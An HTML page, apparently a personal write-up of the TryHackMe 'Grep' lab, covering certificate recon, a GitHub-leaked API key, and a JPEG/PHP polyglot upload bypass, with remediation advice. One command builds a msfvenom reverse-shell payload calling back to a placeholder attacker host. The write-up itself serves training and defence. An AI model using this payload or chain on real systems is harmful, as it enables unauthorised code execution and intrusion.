@@ -1,0 +1,240 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Grep Case File — Manthan Bhatt</title>
+<meta name="description" content="TryHackMe Grep: a vhost from the TLS cert, an API key leaked on GitHub, and a JPEG/PHP polyglot past the upload filter.">
+<meta property="og:title" content="TryHackMe: Grep — Case File">
+<meta property="og:description" content="TLS cert → GitHub-leaked API key → register → upload filter bypass.">
+<meta property="og:image" content="/og-image.png">
+<link rel="icon" href="/favicon.svg">
+<script>
+  try {
+    var t = localStorage.getItem('theme');
+    if (t === 'dark' || (!t && matchMedia('(prefers-color-scheme: dark)').matches)) document.documentElement.classList.add('dark');
+  } catch (e) {}
+</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@400;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6;transition:background-color .3s,color .3s}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px}
+a{color:inherit}
+.mono{font-family:'IBM Plex Mono',monospace}
+code{font-family:'IBM Plex Mono',monospace;font-size:.86em;background:var(--paper-dim);padding:1px 5px;word-break:break-word}
+pre{background:var(--paper-dim);border:1px solid var(--line);padding:14px 16px;overflow-x:auto;margin:12px 0;font-size:12.5px;line-height:1.6}
+pre code{background:none;padding:0;font-size:inherit}
+.dim{color:var(--accent-muted)}
+
+/* top bar */
+.top{display:flex;justify-content:space-between;align-items:center;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{text-decoration:none;color:var(--ink-soft)} .top a:hover{color:var(--ink)}
+.top button{background:none;border:0;color:var(--ink-soft);font:inherit;letter-spacing:inherit;cursor:pointer}
+
+/* header */
+header{padding:56px 0 36px;border-bottom:1px solid var(--line);position:relative}
+.kicker{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--accent-muted)}
+h1{font-family:'IBM Plex Serif',serif;font-size:clamp(30px,5vw,46px);line-height:1.15;margin:14px 0 14px;max-width:78%}
+.lede{color:var(--ink-soft);font-size:17px;max-width:640px}
+.stamp{position:absolute;top:58px;right:0;font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.14em;color:var(--stamp);border:2px solid var(--stamp);padding:6px 12px;transform:rotate(5deg);text-transform:uppercase;opacity:.9;text-align:center;line-height:1.4}
+.meta{display:grid;grid-template-columns:repeat(4,1fr);border:1px solid var(--line);margin-top:32px}
+.meta div{padding:12px 14px;border-right:1px solid var(--line)} .meta div:last-child{border-right:0}
+.meta b{display:block;font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);font-weight:500}
+.meta span{font-size:14px}
+
+/* sections */
+section{padding:48px 0;border-bottom:1px solid var(--line)}
+h2{font-family:'IBM Plex Serif',serif;font-size:24px;font-weight:600;margin-bottom:18px;display:flex;gap:14px;align-items:baseline}
+h2 .n{font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--stamp);letter-spacing:.1em}
+h3{font-family:'IBM Plex Serif',serif;font-size:19px;font-weight:600;margin:34px 0 12px}
+p{color:var(--ink-soft);margin:10px 0} p strong,li strong{color:var(--ink)}
+ul{padding-left:20px;color:var(--ink-soft)} li{margin:6px 0}
+
+/* chain */
+.chain{display:grid;grid-template-columns:repeat(7,1fr);gap:0;margin:8px 0 28px;align-items:stretch}
+.node{border:1px solid var(--line);padding:12px 8px;text-align:center;position:relative;background:var(--paper)}
+.node+.node{border-left:0}
+.node b{display:block;font-family:'IBM Plex Mono',monospace;font-size:12.5px;color:var(--ink);word-break:break-all}
+.node i{display:block;font-style:normal;font-family:'IBM Plex Mono',monospace;font-size:10px;letter-spacing:.06em;text-transform:uppercase;color:var(--accent-muted);margin-top:6px}
+.node.end{background:var(--ink)} .node.end b{color:var(--paper)} .node.end i{color:var(--paper);opacity:.7}
+.node:not(:last-child)::after{content:"→";position:absolute;right:-8px;top:50%;transform:translateY(-50%);background:var(--paper);color:var(--stamp);font-size:13px;z-index:1;line-height:1}
+
+/* tables */
+.tbl{overflow-x:auto;margin:12px 0}
+table{border-collapse:collapse;width:100%;font-size:14px}
+th{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--accent-muted);text-align:left;border-bottom:1.5px solid var(--ink);padding:9px 10px;font-weight:500;white-space:nowrap}
+td{border-bottom:1px solid var(--line);padding:9px 10px;color:var(--ink-soft);vertical-align:top}
+td:first-child{color:var(--ink)}
+.ok{color:var(--stamp);font-family:'IBM Plex Mono',monospace;font-size:12px}
+
+/* reasoning loop */
+.loop{border:1px solid var(--line);margin:14px 0}
+.loop>div{display:grid;grid-template-columns:120px 1fr;border-bottom:1px solid var(--line)}
+.loop>div:last-child{border-bottom:0}
+.loop dt{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);padding:12px 14px;background:var(--paper-dim);border-right:1px solid var(--line)}
+.loop dd{padding:12px 14px;color:var(--ink-soft);font-size:15px;min-width:0}
+.loop dd pre{margin:6px 0 2px}
+.loop .res dt{color:var(--stamp)}
+
+.note{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:12px 16px;margin:16px 0;font-size:15px;color:var(--ink-soft)}
+.note b{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+
+figure{margin:20px 0;border:1px solid var(--line);background:var(--paper-dim)}
+figure img{display:block;width:100%;height:auto}
+figcaption{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.06em;color:var(--accent-muted);padding:8px 12px;border-top:1px solid var(--line);text-transform:uppercase}
+
+.tags{display:flex;flex-wrap:wrap;gap:8px;margin-top:6px}
+.tags span{font-family:'IBM Plex Mono',monospace;font-size:11.5px;letter-spacing:.04em;border:1px solid var(--line);padding:4px 10px;color:var(--ink-soft)}
+footer{padding:32px 0 56px;font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--accent-muted);display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px}
+
+@media (max-width:720px){
+  h1{max-width:100%}
+  .stamp{position:static;display:inline-block;margin-bottom:6px}
+  .meta{grid-template-columns:1fr 1fr} .meta div:nth-child(2){border-right:0} .meta div:nth-child(-n+2){border-bottom:1px solid var(--line)}
+  .chain{grid-template-columns:1fr}
+  .node+.node{border-left:1px solid var(--line);border-top:0}
+  .node:not(:last-child)::after{content:"↓";right:auto;left:50%;top:auto;bottom:-8px;transform:translateX(-50%)}
+  .loop>div{grid-template-columns:1fr} .loop dt{border-right:0;border-bottom:1px solid var(--line);padding:8px 14px}
+}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+@media (min-width:721px){.chain.c5{grid-template-columns:repeat(5,1fr)}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<nav class="top">
+  <a href="/#writeups">← Case files</a>
+  <button id="theme" aria-label="Toggle dark mode">[LIGHT]</button>
+</nav>
+
+<header>
+  <div class="stamp">Closed<br>Upload RCE</div>
+  <div class="kicker">Case 01 · TryHackMe · Web</div>
+  <h1>Grep: a leaked API key to file-upload RCE</h1>
+  <p class="lede">A small PHP app for a company called SearchME. The TLS certificate names the host, a public GitHub repo holds the key that unlocks registration, and the upload filter only checks the first bytes of a file.</p>
+  <p class="dim" style="font-size:13.5px;margin-top:14px">My first case file, written from rough notes with the help of AI, so it is thinner than the later ones: where my notes stop, the page says so instead of filling the gap. Flags, keys and passwords are redacted.</p>
+  <div class="meta">
+    <div><b>Platform</b><span>TryHackMe</span></div>
+    <div><b>Scope</b><span>Web app · Guided</span></div>
+    <div><b>Target</b><span class="mono" style="font-size:13px">grep.thm</span></div>
+    <div><b>Outcome</b><span>Upload filter bypass</span></div>
+  </div>
+</header>
+
+<section id="summary">
+  <h2><span class="n">01</span>Executive summary</h2>
+  <div class="chain c5" aria-label="Attack chain">
+    <div class="node"><b>TLS cert</b><i>vhost + org</i></div>
+    <div class="node"><b>GitHub</b><i>API key</i></div>
+    <div class="node"><b>register</b><i>account</i></div>
+    <div class="node"><b>upload.php</b><i>polyglot</i></div>
+    <div class="node end"><b>PHP exec</b><i>foothold</i></div>
+  </div>
+  <div class="tbl"><table>
+    <thead><tr><th>#</th><th>Step</th><th>Technique</th><th>Weakness</th></tr></thead>
+    <tbody>
+      <tr><td>1</td><td>Port scan → <b>grep.thm</b></td><td>rustscan, nmap cert details</td><td>Hostname and org name in the certificate</td></tr>
+      <tr><td>2</td><td>Org name → <b>valid API key</b></td><td>Google dork on GitHub</td><td>Key committed to a public repo</td></tr>
+      <tr><td>3</td><td>Key → <b>account</b></td><td><code>X-Thm-Api-Key</code> header on registration</td><td>Static shared key as the only gate</td></tr>
+      <tr><td>4</td><td>Account → <b>code execution</b></td><td>JPEG-header + PHP polyglot to <code>upload.php</code></td><td>Magic-byte check instead of real validation</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="method">
+  <h2><span class="n">02</span>Methodology</h2>
+
+  <h3>Phase 1 · Recon</h3>
+  <dl class="loop">
+    <div><dt>Known</dt><dd>One IP.</dd></div>
+    <div><dt>Action</dt><dd><pre><code>rustscan -a $T -- -sC -sV</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>22 (OpenSSH 8.2p1), 80 (Apache 2.4.41 default page), 443 (Apache, <code>403</code>) and 51337 (Apache, <code>400 Bad Request</code>). The certificate on 443 has CN <code>grep.thm</code> and organisation <code>SearchME</code>, so I added <code>grep.thm</code> to <code>/etc/hosts</code>.</dd></div>
+  </dl>
+
+  <h3>Phase 2 · Content discovery</h3>
+  <pre><code>ffuf -w /usr/share/dirb/wordlists/common.txt -u https://grep.thm/public/html/FUZZ -e .php</code></pre>
+  <div class="tbl"><table>
+    <thead><tr><th>Path</th><th>Status</th></tr></thead>
+    <tbody>
+      <tr><td><code>index.php</code></td><td>200</td></tr>
+      <tr><td><code>register.php</code></td><td>200</td></tr>
+      <tr><td><code>admin.php</code>, <code>dashboard.php</code>, <code>upload.php</code></td><td>403</td></tr>
+    </tbody>
+  </table></div>
+  <p>Registration is open; everything interesting is gated.</p>
+
+  <h3>Phase 3 · The API key</h3>
+  <p>In Burp, the app authenticates with a custom header, <code>X-Thm-Api-Key</code>. The key the front end sent did not work. The certificate had already given me the organisation name, so I looked for the company's public code:</p>
+  <pre><code>site:github.com "SearchME" php</code></pre>
+  <p>That found a repo with a different key, and this one was accepted:</p>
+  <figure><img src="img/burp-register.png" alt="Burp Repeater showing a registration request with the X-Thm-Api-Key header redacted and a Registration successful response" loading="lazy"><figcaption>Fig. 1 · Registration succeeds with the GitHub key (redacted)</figcaption></figure>
+  <div class="note"><b>Analyst note</b>The org name in the cert was the pivot. Anything that identifies a company, such as a cert subject, a domain or a product name, is a search term for its public repos.</div>
+
+  <h3>Phase 4 · Upload filter bypass</h3>
+  <dl class="loop">
+    <div><dt>Hypothesis</dt><dd><code>upload.php</code> trusts the first bytes of the file, so a JPEG header followed by PHP will pass.</dd></div>
+    <div><dt>Action</dt><dd><pre><code>{ printf '\xFF\xD8\xFF\xE0'; echo '&lt;?php '; \
+  msfvenom -p php/reverse_php LHOST=&lt;attacker&gt; LPORT=4444 -f raw; } &gt; shell.php</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd><code>{"message":"File uploaded successfully."}</code> from <code>/api/upload.php</code>.</dd></div>
+  </dl>
+  <figure><img src="img/upload-success.png" alt="Browser showing the JSON response File uploaded successfully from grep.thm/api/upload.php" loading="lazy"><figcaption>Fig. 2 · Polyglot accepted by the upload endpoint</figcaption></figure>
+  <p>I tried a few payload variants while working out what the filter checks: a plain <code>fsockopen</code>/<code>proc_open</code> shell, a pentestmonkey <code>php-reverse-shell</code>, and each with a JPEG header and <code>.jpg</code> name.</p>
+
+  <h3>Phase 5 · Room answers</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>Question</th><th>Answer</th></tr></thead>
+    <tbody>
+      <tr><td>API key that allows registration</td><td class="mono">redacted</td></tr>
+      <tr><td>First flag</td><td class="mono">THM{redacted}</td></tr>
+      <tr><td>Email of the <code>admin</code> user</td><td class="mono">admin@searchme2023cms.grep.thm</td></tr>
+      <tr><td>App that checks an email for a leak</td><td class="mono">leakchecker.grep.thm</td></tr>
+      <tr><td>Password of <code>admin</code></td><td class="mono">redacted</td></tr>
+    </tbody>
+  </table></div>
+  <div class="note"><b>Gap in my notes</b>I did not record the steps between the working upload and these answers (how I read the flag, found the leak checker and the admin credentials), so I'm not going to reconstruct them from memory. The answers themselves were accepted by the room.</div>
+</section>
+
+<section id="remediation">
+  <h2><span class="n">03</span>Root causes &amp; remediation</h2>
+  <div class="tbl"><table>
+    <thead><tr><th>Finding</th><th>Risk</th><th>Remediation</th></tr></thead>
+    <tbody>
+      <tr><td>API key committed to a public repo</td><td>Anyone can register and reach authenticated endpoints</td><td>Rotate the key, keep secrets out of source, enable secret scanning</td></tr>
+      <tr><td>Static shared key as the only gate</td><td>One leak breaks the whole control</td><td>Per-user auth, rate limiting, CAPTCHA or approval on registration</td></tr>
+      <tr><td>Upload validated by magic bytes</td><td>Remote code execution as the web user</td><td>Allow-list extensions, re-encode images, store outside the web root, disable script execution in the upload directory</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="lessons">
+  <h2><span class="n">04</span>Lessons</h2>
+  <ul>
+    <li><strong>Certificates are recon.</strong> The cert gave me the vhost and the company name before I sent a single web request.</li>
+    <li><strong>The first key is not always the key.</strong> The one the page used failed; the one in public code worked.</li>
+    <li><strong>Write down the answers as you go.</strong> My notes stopped at the upload, which is why this write-up has a gap.</li>
+  </ul>
+  <h3>Skills demonstrated</h3>
+  <div class="tags">
+    <span>Port scanning</span><span>ffuf</span><span>Burp Suite</span><span>OSINT / dorking</span><span>Secret leakage</span><span>File upload bypass</span><span>PHP polyglots</span><span>Remediation</span>
+  </div>
+</section>
+
+<footer>
+  <span>Flags, secrets and passwords redacted · Written with AI assistance</span>
+  <a href="/#writeups">← Back to case files</a>
+</footer>
+
+</div>
+<script>
+  var b = document.getElementById('theme'), r = document.documentElement;
+  function label(){ b.textContent = r.classList.contains('dark') ? '[DARK]' : '[LIGHT]'; }
+  label();
+  b.onclick = function(){ var d = r.classList.toggle('dark'); try { localStorage.setItem('theme', d ? 'dark' : 'light'); } catch(e){} label(); };
+</script>
+</body>
+</html>
